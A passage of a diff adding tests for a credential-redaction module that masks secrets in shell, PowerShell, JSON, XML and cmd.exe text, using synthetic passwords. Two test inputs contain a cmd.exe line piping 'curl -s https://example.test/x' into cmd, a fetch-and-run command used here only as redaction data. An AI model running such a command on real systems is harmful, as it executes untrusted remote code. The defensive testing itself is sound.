@@ -5,17 +5,26 @@ from __future__ import annotations
 
 import base64
 import json
+import shlex
+from collections.abc import Iterator
+from typing import Any
 
 import pytest
+from hypothesis import HealthCheck, assume, given, settings
+from hypothesis import strategies as st
 from named_cases_helpers import named_cases
 from redaction_structured_cases import (
+    COMMAND_PAST_A_QUOTE,
     HEX,
     PEM_BEGIN,
     PEM_BODY,
     PEM_END,
     assert_linear_work,
+    escaped_quote_values,
+    escaped_quotes,
 )
 
+from kiro_crew import security
 from kiro_crew.security.redaction_structured import TAG, TableError, build_table, redact
 from kiro_crew.security.redaction_structured.table import ROWS, TABLE
 from kiro_crew.testing.synthetic_credentials import (
@@ -167,6 +176,67 @@ def test_after_a_colon_only_an_unquoted_value_is_read_up_to_a_colon() -> None:
         r"re.compile(r'(?:password=|token=)(\S+)')",
         "(?i:password=.*?|pwd=.*?)",
         "grep -E 'WARNING:root:password=|WARNING:root:api_key=' app.log",
+    ):
+        assert redact(text)[0] == text
+
+
+@pytest.mark.parametrize("drive", ["$env:", "$Env:", "$ENV:"])
+def test_a_quoted_value_set_on_the_environment_drive_is_masked(drive: str) -> None:
+    value = "FAKEfake0000TESTtest1111"
+    # Read as after ``export``: only the value is masked, a blank-led one too.
+    for quote in ("'", '"'):
+        for written in (value, f" {value}"):
+            text = f"{drive}API_KEY={quote}{written}{quote}; ./deploy.ps1"
+            assert redact(text)[0] == f"{drive}API_KEY={quote}{TAG}{quote}; ./deploy.ps1"
+    args = json.dumps({"command": f'{drive}API_KEY="{value}"'})
+    assert redact(args)[0] == json.dumps({"command": f'{drive}API_KEY="{TAG}"'})
+    # A ``$`` that is not a whole reference is part of a written value.
+    for written in (
+        "'$3cr!tPa55w0rdFAKE'",
+        '"$-Zq9vLm2Rt7XwFAKE"',
+        '"$!Zq9vLm2Rt7XwFAKE"',
+        '"$PREFIX-Zq9vLm2Rt7XwFAKE"',
+    ):
+        quote = written[0]
+        text = f"{drive}DB_PASSWORD={written}"
+        assert redact(text)[0] == f"{drive}DB_PASSWORD={quote}{TAG}{quote}"
+    # An assignment inside a command string is read, a ``\"``-quoted one too.
+    nested = f"pwsh -Command \"{drive}API_KEY='{value}'; ./run.ps1\""
+    assert redact(nested)[0] == f"pwsh -Command \"{drive}API_KEY='{TAG}'; ./run.ps1\""
+    for written in (value, f" {value}"):
+        text = f'pwsh -Command "{drive}API_KEY=\\"{written}\\"; ./run.ps1"'
+        assert redact(text)[0] == f'pwsh -Command "{drive}API_KEY=\\"{TAG}\\"; ./run.ps1"'
+    # A whole reference is not a written value.
+    for text in (
+        f'{drive}API_KEY="$secret"',
+        f'{drive}API_KEY="${{token}}"',
+        f'{drive}API_KEY="$(Get-Secret)"',
+        f'{drive}API_KEY="$_"',
+        f'{drive}GH_TOKEN="$env:GITHUB_TOKEN"',
+        f'{drive}API_KEY="$global:apiKey"',
+        json.dumps({"command": f'{drive}GH_TOKEN="$env:GITHUB_TOKEN"'}),
+    ):
+        assert redact(text)[0] == text
+    # An empty string clears the variable.
+    for text in (
+        f"{drive}API_KEY=''; {drive}TOKEN=''",
+        f"{drive}API_KEY=''; Write-Output 'ready to go now'",
+        f"& {{{drive}GITHUB_TOKEN=''}}; gh auth status; Write-Host ''",
+        json.dumps({"command": f"{drive}GITHUB_TOKEN=''\n{drive}NPM_TOKEN=''"}),
+    ):
+        assert redact(text)[0] == text
+    # The drive's string closing right after the ``=`` or the value's opening quote: no value.
+    closing = f'lines.append("{drive}GITHUB_TOKEN=" + token + ";")'
+    opening = f'lines.append("{drive}GITHUB_TOKEN=\'" + token + "\'")'
+    for text in (
+        f'Write-Host "{drive}PASSWORD=" + $pw + " done"',
+        f"Write-Output '{drive}API_KEY='; Write-Output 'ready'",
+        closing,
+        json.dumps({"command": closing}),
+        f'cmd = "{drive}API_KEY=\'" + api_key + "\'"',
+        f"cmd = '{drive}API_KEY=\"' + key + '\"'",
+        opening,
+        json.dumps({"command": opening}),
     ):
         assert redact(text)[0] == text
 
@@ -499,3 +569,663 @@ def test_a_fixed_shape_key_after_an_opener_with_a_blank_after_the_equals_is_mask
     secret = aws_secret(1)
     out = redact(f"{lead}SecretAccessKey= {secret}")[0]
     assert secret not in out
+
+
+# ── A quoted value holding a quote its quoting escapes ──
+
+
+def _read_on(text: str) -> tuple[str, list[Any]]:
+    """*text* read as a cron's run text is read."""
+    with escaped_quotes():
+        return redact(text)
+
+
+@pytest.mark.parametrize("head", ["a", "ab", "abcdef"])
+def test_a_quoted_value_is_masked_through_a_quote_its_quoting_escapes(head: str) -> None:
+    for text, written in escaped_quote_values(head, synth(14, ALNUM, 71)):
+        assert _read_on(text)[0] == text.replace(written, TAG), text
+
+
+@pytest.mark.parametrize("head,tail", [("+" + synth(6, ALNUM, 74), synth(8, ALNUM, 75) + "&")])
+def test_an_operator_at_a_values_own_quote_is_no_code(head: str, tail: str) -> None:
+    for text, written in escaped_quote_values(head, tail):
+        assert _read_on(text)[0] == text.replace(written, TAG), text
+
+
+@pytest.mark.parametrize("text,shown,logged", COMMAND_PAST_A_QUOTE)
+def test_a_value_is_read_past_its_escaped_quote_only_where_it_is_asked(
+    text: str, shown: str | None, logged: str
+) -> None:
+    # By default a quoted value ends at its first quote, as before, so what the shell runs past
+    # that quote stays visible; a cron's run text (``escaped_quotes=True``) reads the value on
+    # past the escaped quote and masks it whole.
+    assert security.redact(text) == (text if shown is None else shown)
+    assert security.redact(text, escaped_quotes=True) == logged
+
+
+_ENDS = synth(14, ALNUM, 72)
+
+
+@pytest.mark.parametrize(
+    "text,masked",
+    [
+        # An escaped backslash before the closing quote: in JSON, one level down, in a shell.
+        (
+            json.dumps({"password": _ENDS + "\\", "user": "bob"}),
+            json.dumps({"password": "#", "user": "bob"}).replace("#", TAG),
+        ),
+        (
+            json.dumps(json.dumps({"password": _ENDS + "\\", "user": "bob"})),
+            json.dumps(json.dumps({"password": "#", "user": "bob"})).replace("#", TAG),
+        ),
+        (f'DB_PASSWORD="{_ENDS}\\\\" next=1', f'DB_PASSWORD="{TAG}" next=1'),
+        # Read as an escape, a backslash before a single quote leaves no close before the line
+        # end, or puts it on the next string's opening quote, which ends no value.
+        (f"PASSWORD='{_ENDS}\\'", f"PASSWORD='{TAG}'"),
+        (f"password='{_ENDS}\\' && echo 'x'", f"password='{TAG}' && echo 'x'"),
+        (
+            f"PGPASSWORD='{_ENDS}\\' psql -h db -U app -c 'select 1'",
+            f"PGPASSWORD='{TAG}' psql -h db -U app -c 'select 1'",
+        ),
+        (f"PASSWORD='{_ENDS}\\' USER='bob'", f"PASSWORD='{TAG}' USER='bob'"),
+        # No closing quote after an escaped one: the value ends at its first quote, as on
+        # main, and so does one the gate refuses read to its escaped closer, or one a
+        # command or the next attribute follows (a backslash escapes nothing in cmd.exe or
+        # an XML attribute).
+        (
+            f'<user name="tomcat" password="{_ENDS}\\" roles="admin"/>',
+            f'<user name="tomcat" password="{TAG}" roles="admin"/>',
+        ),
+        (f'<user password="{_ENDS}\\" id="5"/>', f'<user password="{TAG}" id="5"/>'),
+        # The next attribute stays as written whatever characters its name holds.
+        (
+            f'<user password="{_ENDS}\\" alias·name="example"/>',
+            f'<user password="{TAG}" alias·name="example"/>',
+        ),
+        (f'<input password="{_ENDS}\\" @click="go"/>', f'<input password="{TAG}" @click="go"/>'),
+        (f'<input password="{_ENDS}\\" [value]="v"/>', f'<input password="{TAG}" [value]="v"/>'),
+        (
+            f'<user password="{_ENDS}\\" \u0663x="example"/>',
+            f'<user password="{TAG}" \u0663x="example"/>',
+        ),
+        (
+            f'**password="{_ENDS}\\"** and **user="bob"**',
+            f'**password="{TAG}"** and **user="bob"**',
+        ),
+        (
+            f'<user password="{_ENDS}\\" ne\u0301e="example"/>',
+            f'<user password="{TAG}" ne\u0301e="example"/>',
+        ),
+        (
+            f'<user password="{_ENDS}\\" a\u20acb="example"/>',
+            f'<user password="{TAG}" a\u20acb="example"/>',
+        ),
+        (f'PASSWORD="{_ENDS}\\",USER="bob"', f'PASSWORD="{TAG}",USER="bob"'),
+        (f'<user password="{_ENDS}\\"\tid = "5"/>', f'<user password="{TAG}"\tid = "5"/>'),
+        (f'set PASSWORD="{_ENDS}\\"', f'set PASSWORD="{TAG}"'),
+        (f'set PASSWORD="{_ENDS}\\" & echo "x"', f'set PASSWORD="{TAG}" & echo "x"'),
+        # A line ``set`` or ``setx`` leads, also after a diff marker or with the key glued
+        # after a ``;``.
+        (f'set PASSWORD="{_ENDS}\\"&echo "x"', f'set PASSWORD="{TAG}"&echo "x"'),
+        (f'+set PASSWORD="{_ENDS}\\"|echo "x"', f'+set PASSWORD="{TAG}"|echo "x"'),
+        (
+            f'setx CONN=db;PASSWORD="{_ENDS}\\";echo "x"',
+            f'setx CONN=db;PASSWORD="{TAG}";echo "x"',
+        ),
+        (
+            f'set PASSWORD="{_ENDS}\\"&curl -s https://example.test/x|cmd&x"',
+            f'set PASSWORD="{TAG}"&curl -s https://example.test/x|cmd&x"',
+        ),
+        (
+            f"set PASSWORD='{_ENDS}''&curl -s https://example.test/x|cmd&x'",
+            f"set PASSWORD='{TAG}''&curl -s https://example.test/x|cmd&x'",
+        ),
+        (f'secret="{_ENDS}\\"/>text "here"', f'secret="{TAG}"/>text "here"'),
+        (f'DB_PASSWORD="{_ENDS}\\" xxxxxxxx"', f'DB_PASSWORD="{TAG}" xxxxxxxx"'),
+        # A shell line whose rest leaves a quote open after the quote read on to.
+        (
+            f'DB_PASSWORD="{_ENDS}\\" ./run --msg=" it\'s done"',
+            f'DB_PASSWORD="{TAG}" ./run --msg=" it\'s done"',
+        ),
+        (
+            f'DB_PASSWORD="{_ENDS}\\" echo --tag=" ok" done',
+            f'DB_PASSWORD="{TAG}" echo --tag=" ok" done',
+        ),
+        # An attribute alone on an indented line of a multi-line tag.
+        (
+            f'<user name="tomcat"\n      password="{_ENDS}\\" roles="admin"/>',
+            f'<user name="tomcat"\n      password="{TAG}" roles="admin"/>',
+        ),
+        (
+            f'      password="{_ENDS}\\" roles="admin"/>',
+            f'      password="{TAG}" roles="admin"/>',
+        ),
+        # A line cmd.exe's ``^`` continues, where a backslash escapes nothing.
+        (
+            f'myapp.exe --conn ^\nPASSWORD="{_ENDS}\\" & echo x"',
+            f'myapp.exe --conn ^\nPASSWORD="{TAG}" & echo x"',
+        ),
+        (
+            f'SET CONN=Server=db;Password="{_ENDS}\\"&echo "done"',
+            f'SET CONN=Server=db;Password="{TAG}"&echo "done"',
+        ),
+        (
+            f'<user password="{_ENDS}\\" title=\'"Save"\'/>',
+            f'<user password="{TAG}" title=\'"Save"\'/>',
+        ),
+    ]
+    + [
+        # The next attribute opens with ``" `` or ``",`` on a line a shell assignment's lead
+        # could start: one blank, none, or a diff's ``+`` or ``+ ``.
+        (
+            f'<user name="x"\n{lead}password="{_ENDS}\\" title=\'"{rest}\'/>',
+            f'<user name="x"\n{lead}password="{TAG}" title=\'"{rest}\'/>',
+        )
+        for lead in (" ", "", "+", "+ ")
+        for rest in (" a", ", note")
+    ]
+    + [
+        # A ``>`` at the line's end, after the next attribute's quote, is no redirection, and
+        # a quote opened inside a word does not run on to a later line.
+        (
+            f'<user name="x"\n{lead}password="{_ENDS}\\" {rest}',
+            f'<user name="x"\n{lead}password="{TAG}" {rest}',
+        )
+        for lead in (" ", "", "+", "+ ")
+        for rest in ("note='a\">\nb'/>", "note=\" it's\"/>\n<!-- don't -->")
+    ],
+)
+def test_a_quoted_value_ending_in_a_backslash_keeps_its_mask(text: str, masked: str) -> None:
+    assert _read_on(text)[0] == masked
+
+
+_MEMBER = synth(12, ALNUM, 78)
+
+
+@pytest.mark.parametrize(
+    "value",
+    [_MEMBER[:3] + '"' + sep + _MEMBER[3:] for sep in (";", "&", "|", "<", ">", ' id="')]
+    + ['abcd"efgh', 'ab"cd"ef']
+    # A short head and words after the quote: the pieces are not read for words.
+    + ['ab"cd ef']
+    + [_MEMBER[:6] + '"(' + _MEMBER[6:] + ")", _MEMBER[:3] + '"&"' + _MEMBER[3:]]
+    + [_MEMBER[:6] + '" ' + _MEMBER[6:] + " "]
+    + [_MEMBER[:2] + "'kP\"" + _MEMBER[2:], _MEMBER[:8] + "'k\"" + _MEMBER[8:], _ENDS + "'"]
+    + [_MEMBER + "\\"],
+)
+def test_a_json_member_is_masked_whole_past_an_escaped_quote(value: str) -> None:
+    # A backslash always escapes a JSON string's quote, so only a value wrapped in
+    # escaped quotes is read for code that joins strings, and the value is measured as
+    # written. In a single-quoted
+    # dict member (Python, JS) an odd run of backslashes escapes a ``'`` too; an even
+    # run is the value's own backslashes.
+    plain = json.dumps(value)[1:-1]
+    single = value.replace("\\", "\\\\").replace("'", "\\'")
+    texts = [
+        (json.dumps({"password": value}), plain),
+        (json.dumps(json.dumps({"password": value})), json.dumps(plain)[1:-1]),
+        (f"{{'password': '{single}', 'user': 'bob'}}", single),
+    ]
+    for text, written in texts:
+        assert _read_on(text)[0] == text.replace(written, TAG), text
+
+
+_PW = synth(12, ALNUM, 79)
+
+
+@pytest.mark.parametrize(
+    "text,written",
+    [
+        # A ``key:`` line: a backslash escapes in double quotes, and a doubled ``''`` is
+        # one quote in single quotes, also after a backslash, which escapes nothing there.
+        (f'password: "{_PW[:3]}\\";{_PW[3:]}"', f'{_PW[:3]}\\";{_PW[3:]}'),
+        (f"password: '{_PW[:3]}'';{_PW[3:]}'", f"{_PW[:3]}'';{_PW[3:]}"),
+        (f"password: '{_PW[:3]}\\'';{_PW[3:]}'", f"{_PW[:3]}\\'';{_PW[3:]}"),
+        (f"password: '{_PW[:3]}'';{_PW[3:]}' # note", f"{_PW[:3]}'';{_PW[3:]}"),
+        # No piece has 6 characters: the value is measured whole.
+        (f'DB_PASSWORD="{_PW[:4]}\\"{_PW[4:9]}"', f'{_PW[:4]}\\"{_PW[4:9]}'),
+        (f"password: '{_PW[:4]}''{_PW[4:9]}'", f"{_PW[:4]}''{_PW[4:9]}"),
+        # A shell line: the splice ``'\''`` and a doubled ``''`` join two strings, also
+        # after a backslash; the line may be a unified diff's, or an indented one led by
+        # ``export``.
+        (f"DB_PASSWORD='{_PW[:3]}'\\'';{_PW[3:]}'", f"{_PW[:3]}'\\'';{_PW[3:]}"),
+        (f"PASSWORD='{_PW[:3]}\\'';{_PW[3:]}'", f"{_PW[:3]}\\'';{_PW[3:]}"),
+        (f'-DB_PASSWORD="{_PW[:3]}\\"&{_PW[3:]}"', f'{_PW[:3]}\\"&{_PW[3:]}'),
+        (f'    export DB_PASSWORD="{_PW[:3]}\\";{_PW[3:]}"', f'{_PW[:3]}\\";{_PW[3:]}'),
+        (f'DB_PASSWORD="{_PW[:3]}\\";{_PW[3:]}" && run', f'{_PW[:3]}\\";{_PW[3:]}'),
+        # A shell trace (``set -x``) writes an assignment after ``+ ``.
+        (f"+ DB_PASSWORD='{_PW[:3]}'\\'';{_PW[3:]}'", f"{_PW[:3]}'\\'';{_PW[3:]}"),
+    ]
+    + [
+        (f'{lead}"{_PW[:n]}\\"{sep}{_PW[n:]}{end}"', f'{_PW[:n]}\\"{sep}{_PW[n:]}{end}')
+        for lead in ("DB_PASSWORD=", "export DB_PASSWORD=", "declare DB_PASSWORD=")
+        for sep, end in ((";", ""), ("&", ""), ("|", ""), ("(", ")"))
+        for n in (2, 8)
+    ]
+    + [
+        (f'{lead}"{_PW[:n]}\\"{sep}{_PW[n:]}"', f'{_PW[:n]}\\"{sep}{_PW[n:]}')
+        for lead in ("DB_PASSWORD=", "export DB_PASSWORD=")
+        for sep in ("<", ">", "/>")
+        for n in (2, 8)
+    ],
+)
+def test_a_value_whose_quote_can_only_be_escaped_is_masked_whole(text: str, written: str) -> None:
+    assert _read_on(text)[0] == text.replace(written, TAG)
+
+
+@pytest.mark.parametrize(
+    "text",
+    [
+        '{"password": "\\"${DB_PASSWORD}\\""}',
+        'DB_PASSWORD="\\"$(cat pw.txt)\\""',
+        'secret = "\\"%s\\"" % value',
+        "DB_PASSWORD='${PW}'\\''${SUFFIX}'",
+        "export PASSWORD='it'\\''s a secret value'",
+        "ssh host 'export PASSWORD='\\''${PW}'\\'' && run'",
+        "token = '\\'' + token + '\\''",
+        'password="a\\" + b + \\"c"',
+        '{"password": "\\" + getpass() + \\""}',
+        "api_key = ''' + key + '''",
+        "password = '\\'' . $pw . '\\'';",
+        "password = '\\'' .. pw .. '\\''",
+        "password = '\\''.$pw.'\\'';",
+        "password = '\\'' .. pw .. '\\'' .. 'x'",
+        "password = '\\'' .. pw .. '\\'' -- don't",
+        '{"password": "\\" . $pw . \\""}',
+        "ssh host 'mysql --password='\\''\"${DB_PASSWORD}\"'\\'' -e x'",
+        "ssh host 'mysql --password='\\''\"$(cat /run/pw)\"'\\'' -e x'",
+        "$cmd = \"ssh db 'mysql --password='\\''\" . $password . \"'\\'' -e x'\";",
+        "cmd = f\"ssh db 'mysql --password='\\''{shlex.quote(pw)}'\\'' -e x'\"",
+        "password='\\''\"%-8s\"'\\''",
+        "ssh db 'mysql --password='\\''\"abcd\"'\\'' -e x'",
+        "password='x'\\''\"#{pw}\"'\\''y'",
+        "ssh host 'mysql --password='\\'' . $pw . '\\'' -e x'",
+        'secret = "\\"%-10s\\"" % pw',
+        '{"password": "\\"[REDACTED: credential]\\""}',
+        'password: "\\"%-10s\\""',
+        '{"secret": "use \\"kirocrew secret set\\" to add one"}',
+    ],
+)
+def test_a_placeholder_words_a_command_or_a_mask_between_escaped_quotes_stays(text: str) -> None:
+    assert _read_on(text)[0] == text
+
+
+# ── A shell word is read whole ──
+
+_SHELL_SPECIALS = "'\"\\$` "
+_PRINTABLE = "".join(chr(c) for c in range(0x20, 0x7F))
+
+
+def _single(text: str) -> str:
+    return "'" + text.replace("'", "'\\''") + "'"
+
+
+def _double(text: str) -> str:
+    return '"' + "".join("\\" + c if c in '"\\$`' else c for c in text) + '"'
+
+
+_WRITERS = {"shlex": shlex.quote, "single": _single, "double": _double}
+
+
+@st.composite
+def _shell_words(draw: st.DrawFn) -> tuple[str, str]:
+    """A password of 6 to 64 printable ASCII characters holding each of ``' " \\ $ ` `` and a
+    blank, and a shell word that writes it: ``shlex.quote``, single quotes with ``'\\''``,
+    double quotes with a backslash before ``" \\ $ ` ``, or three pieces each written one of
+    those ways (or bare when it is alphanumeric and not the first)."""
+    rest = draw(st.lists(st.sampled_from(_PRINTABLE), max_size=58))
+    for ch in _SHELL_SPECIALS:
+        rest.insert(draw(st.integers(0, len(rest))), ch)
+    password = "".join(rest)
+    form = draw(st.sampled_from((*_WRITERS, "pieces")))
+    if form != "pieces":
+        return password, _WRITERS[form](password)
+    a, b = sorted(draw(st.sets(st.integers(1, len(password) - 1), min_size=2, max_size=2)))
+    word = ""
+    for i, piece in enumerate((password[:a], password[a:b], password[b:])):
+        if i and piece.isascii() and piece.isalnum() and draw(st.booleans()):
+            word += piece
+        else:
+            written = draw(st.sampled_from(tuple(_WRITERS.values())))(piece)
+            word += _single(piece) if written == piece else written
+    return password, word
+
+
+@settings(max_examples=300, deadline=None, suppress_health_check=[HealthCheck.too_slow])
+@given(
+    _shell_words(),
+    st.sampled_from(("export DB_PASSWORD=", "DB_PASSWORD=")),
+    st.sampled_from(("", " # note", "; echo ok", " && run")),
+)
+def test_a_shell_word_is_masked_whole_however_it_is_quoted(
+    word: tuple[str, str], lead: str, tail: str
+) -> None:
+    from kiro_crew.security.redaction_structured.known_key import _reads_on, _written
+
+    password, written = word
+    quote = next(ch for ch in written if ch in "'\"")
+    # The gate's own reading of the value: a password that reads as a placeholder, words, a
+    # template or code that joins strings between the quotes its word opens with is no
+    # written value however it is quoted.
+    assume(_written(password))
+    assume(_reads_on(password.split(quote), True, quote == "'", literal=True))
+    text = lead + written + tail
+    start = len(lead) + (written[0] in "'\"")
+    end = len(lead) + len(written) - (written[-1] in "'\"")
+    assert _read_on(text)[0] == text[:start] + TAG + text[end:], text
+
+
+_WORD_TAIL = synth(14, ALNUM, 76)
+
+
+@pytest.mark.parametrize(
+    "text,masked",
+    [
+        # An expansion outside single quotes writes no written value: the word is read as it
+        # is without the shell reading, to its first quote.
+        (f"DB_PASSWORD=\"ab$X\"'{_WORD_TAIL}'", f"DB_PASSWORD=\"ab$X\"'{_WORD_TAIL}'"),
+        (f"export DB_PASSWORD='ab'\"${{SUFFIX}}\"'{_WORD_TAIL}'", None),
+        (f"DB_PASSWORD='ab'`id`'{_WORD_TAIL}'", None),
+        (f"DB_PASSWORD='{_WORD_TAIL}'\"$X\"", f"DB_PASSWORD='{TAG}'\"$X\""),
+        # Inside single quotes ``$`` and a backquote are written as they are.
+        (f"DB_PASSWORD='ab'\"'\"'$X`{_WORD_TAIL}'", f"DB_PASSWORD='{TAG}'"),
+    ],
+)
+def test_a_shell_word_holding_an_expansion_or_code_keeps_its_reading(
+    text: str, masked: str | None
+) -> None:
+    assert _read_on(text)[0] == (text if masked is None else masked)
+
+
+@pytest.mark.parametrize(
+    "text,masked",
+    [
+        # In double quotes a backslash escapes only ``$ ` " \`` and a line end: before ``q``
+        # the shell keeps it, so ``a\q"z7`` is six characters and ``a\q"z`` five.
+        ('password="a\\q\\""\'z7\'', f"password=\"{TAG}'"),
+        ('password="a\\qq\\""\'z7\'', f"password=\"{TAG}'"),
+        ('password="a\\q\\""\'z\'', None),
+        # In ``$'...'`` it keeps one before what starts no escape there, an ``x`` with no hex
+        # digit after it and a ``c`` ending the string; ``\x41`` writes ``A`` (``abA``).
+        ("password='ab'$'c\\qd'", f"password='{TAG}'"),
+        ("password='abc'$'\\xg'", f"password='{TAG}'"),
+        ("password='abcd'$'\\c'", f"password='{TAG}'"),
+        ("password='ab'$'\\x41'", None),
+    ],
+)
+def test_a_backslash_the_shell_keeps_counts_in_the_value(text: str, masked: str | None) -> None:
+    assert _read_on(text)[0] == (text if masked is None else masked)
+
+
+#: A word in each quoting state and the value it writes, as bash 5.2 printed it in a UTF-8
+#: locale: a ``$`` that starts no expansion is written, and each ``$'...'`` escape is read
+#: with its operand.
+SHELL_WRITES = [
+    ('"ab$"', "ab$"),
+    ("'ab'$", "ab$"),
+    ('"a$\'b"', "a$'b"),
+    ("'ab'$%", "ab$%"),
+    ('"$\\"abcd"', '$"abcd'),
+    ('"a\\q\\""\'z7\'', 'a\\q"z7'),
+    ("'abc'$'\\x41'", "abcA"),
+    ("'a'$'\\101\\x42\\u0043\\U00000044'", "aABCD"),
+    ("'a'$'\\ca\\c\\\\\\\\'", "a\x01\x1c\\"),
+    ("'a'$'\\xg\\ug\\c'", "a\\xg\\ug\\c"),
+    ("'a'$'\\xc3\\xa9'", "a\u00e9"),
+    ("'a'$'\\e\\q\\''", "a\x1b\\q'"),
+    ("'ab'$\"cd\"", "abcd"),
+    ("ab\\'c\\ d", "ab'c d"),
+    ("$'a\\tb'c", "a\tbc"),
+]
+
+
+def _shell_word_value(word: str) -> str | None:
+    from kiro_crew.security.redaction_structured.known_key import _Reader, _shell_word
+
+    read = _shell_word(_Reader(word, True), 0)
+    return None if read is None else read[2]
+
+
+@pytest.mark.parametrize("word,value", SHELL_WRITES)
+def test_a_shell_word_reads_as_the_value_bash_writes(word: str, value: str) -> None:
+    assert _shell_word_value(word) == value
+
+
+@pytest.mark.parametrize(
+    "word,value",
+    [
+        # An expansion writes no written value.
+        *((w, None) for w in ('"ab$X"', "'ab'$1", "'ab'\"$-\"", "'ab'${X}", "'ab'$(x)")),
+        *((w, None) for w in ("'ab'`x`", "'ab'$[X]")),
+        # What the shell's version or the locale decides is read as the longer value: a
+        # ``\u`` or ``\U`` from U+0080 up as the escape a C locale writes back.
+        ("'ab'$'\\uD800'", "ab\\uD800"),
+        ("'a'$'\\u00e9'", "a\\u00E9"),
+        ("'a'$'\\U0001F600'", "a\\U0001F600"),
+        ("'ab'$'\\x{41}'", "ab\\x{41}"),
+        ("'a'$'b\\x00c'", "ab\x00c"),
+    ],
+)
+def test_a_shell_word_the_shell_does_not_settle_keeps_its_reading(
+    word: str, value: str | None
+) -> None:
+    assert _shell_word_value(word) == value
+
+
+@pytest.mark.parametrize(
+    "text,masked",
+    [
+        # A ``$`` that starts no expansion is a character of the value, also at a piece's start.
+        ('password="ab\\"cd$"\'efgh\'', f"password=\"{TAG}'"),
+        ('password="ab\\"cd"ef$', f'password="{TAG}'),
+        ('password="ab\\"$"\'cd\'', f"password=\"{TAG}'"),
+        ("DB_PASSWORD='$PW'\\''$X'", f"DB_PASSWORD='{TAG}'"),
+        # An escape counts as the character it writes: ``abcA`` is short.
+        ("password='abc'$'\\x41'", None),
+        ("password='abcde'$'\\101'", f"password='{TAG}'"),
+        # A C locale writes ``abcd\u00E9`` (ten characters) where a UTF-8 one writes five.
+        ("password='abcd'$'\\u00e9'", f"password='{TAG}'"),
+        # The 512 bounds the word as written, never a locale's longer reading of it.
+        ("password='ab'$'" + "\\uE9" * 100 + "'", f"password='{TAG}'"),
+    ],
+)
+def test_a_shell_value_is_judged_on_what_the_shell_writes(text: str, masked: str | None) -> None:
+    assert _read_on(text)[0] == (text if masked is None else masked)
+
+
+def _ansi_c_quoted(text: str) -> str:
+    return "$'" + "".join({"\\": "\\\\", "'": "\\'", "\t": "\\t"}.get(c, c) for c in text) + "'"
+
+
+_ASSIGNMENT_WRITERS = (*_WRITERS.values(), _ansi_c_quoted)
+
+#: A password, the word bash 5.2 ``printf 'password=%q'`` writes for it (``$'...'`` when it
+#: holds a control character, else a backslash before each character the shell reads), and
+#: whether the gate takes the value: 6 characters or more that read as written.
+PRINTF_Q = [
+    ("Tr0ub4dor's\tHorseBattery9", "$'Tr0ub4dor\\'s\\tHorseBattery9'", True),
+    ("xK9mq2Lz\tVb7Qw", "$'xK9mq2Lz\\tVb7Qw'", True),
+    ("Zq8v'Lm5 Px", "Zq8v\\'Lm5\\ Px", True),
+    ('"Tr0ub4dor', '\\"Tr0ub4dor', True),
+    ("Zq8v$Lm5`Px\\", "Zq8v\\$Lm5\\`Px\\\\", True),
+    # A bracket or parenthesis after the shell's backslash is a character of the value.
+    ("Tr0ub(4dor)9", "Tr0ub\\(4dor\\)9", True),
+    ("Zq8v[Lm5]Px", "Zq8v\\[Lm5\\]Px", True),
+    ("a'b\tc", "$'a\\'b\\tc'", False),
+    ("ab'cd", "ab\\'cd", False),
+    ("changeme", "changeme", False),
+]
+
+
+@pytest.mark.parametrize(
+    "word,taken",
+    [
+        (word, taken)
+        for password, printf_q, taken in PRINTF_Q
+        for word in dict.fromkeys((printf_q, *(q(password) for q in _ASSIGNMENT_WRITERS)))
+    ],
+)
+def test_an_assignment_is_masked_whole_however_its_value_is_quoted(word: str, taken: bool) -> None:
+    # Whatever starts the word (``$'``, a backslash, a bare character, a quote), the value it
+    # writes is masked inside the quote it opens with, or whole when none does.
+    text = "password=" + word
+    lead = 2 if word.startswith("$'") else int(word[0] in "'\"")
+    masked = "password=" + word[:lead] + TAG + (word[-1] if lead else "")
+    assert _read_on(text)[0] == (masked if taken else text)
+
+
+@pytest.mark.parametrize(
+    "value",
+    [
+        # Code, as every caller reads an unquoted value: a call, an index, a dotted name.
+        "getpass()",
+        'settings["demo"]',
+        "os.environ['X']",
+        "Zq8v.Lm5Px",
+        # A word holding no quote and no backslash writes itself.
+        "Zq8v,Lm5Px",
+        "Zq8vLm5Px,user=bob",
+    ],
+)
+def test_an_unquoted_value_that_is_code_or_writes_itself_keeps_every_callers_reading(
+    value: str,
+) -> None:
+    text = "password=" + value
+    assert _read_on(text)[0] == redact(text)[0]
+
+
+@pytest.mark.parametrize(
+    "text,masked",
+    [
+        # A dotenv value reads on past the ``|``, ``<`` or ``>`` that ends a shell word.
+        ("DB_PASSWORD=Zq8vLm|5Px", f"DB_PASSWORD={TAG}"),
+        ("DB_PASSWORD=Zq8vLm>5Px", f"DB_PASSWORD={TAG}"),
+        ("DB_PASSWORD=Zq8vLm<5Px # c", f"DB_PASSWORD={TAG} # c"),
+        # The default reading closes ``\"`` on ``\"``; the shell word ends at the blank.
+        ('password=\\"Tr0ub4dor Px\\"', f'password={TAG}\\"'),
+    ],
+)
+def test_a_shell_word_is_masked_as_far_as_the_default_reading_masks(text: str, masked: str) -> None:
+    assert TAG in redact(text)[0]
+    assert _read_on(text)[0] == masked
+
+
+@pytest.mark.parametrize(
+    "text,masked",
+    [
+        # A rest that leaves a quote open reads ``$'...'`` and ``$"..."`` as a quoted value:
+        # to the first quote after the opening one.
+        ("DB_PASSWORD=$'xK9mq2Lz\\tVb7Qw' isn't valid", f"DB_PASSWORD=$'{TAG}' isn't valid"),
+        ('DB_PASSWORD=$"xK9mq2LzVb7Qw" isn\'t valid', f'DB_PASSWORD=$"{TAG}" isn\'t valid'),
+        ("DB_PASSWORD=$'Tr0ub4dor\\'s\\tHorse9' isn't", f"DB_PASSWORD=$'{TAG}'s\\tHorse9' isn't"),
+        # A bare-led word holding no quote the shell reads ends where the shell ends it.
+        ("DB_PASSWORD=Zq8v\\'Lm5\\ Px won't rotate", f"DB_PASSWORD={TAG} won't rotate"),
+        ("DB_PASSWORD=\\\"Tr0ub4dor won't", f"DB_PASSWORD={TAG} won't"),
+        ("password=$'ab\\tc' isn't", None),
+    ],
+)
+def test_a_shell_word_before_an_open_quote_is_read_to_its_first_quote(
+    text: str, masked: str | None
+) -> None:
+    assert _read_on(text)[0] == (text if masked is None else masked)
+
+
+@pytest.mark.parametrize("lead", ["", "\\'"])
+def test_a_shell_word_that_opens_with_no_quote_runs_at_most_512_characters(lead: str) -> None:
+    for size, masked in ((512, True), (513, False)):
+        text = "password=" + lead + synth(size - len(lead), ALNUM, 80)
+        assert _read_on(text)[0] == (f"password={TAG}" if masked else text), size
+
+
+@pytest.mark.parametrize(
+    "text,masked",
+    [
+        ('password="",user="admin",host="db.internal"', None),
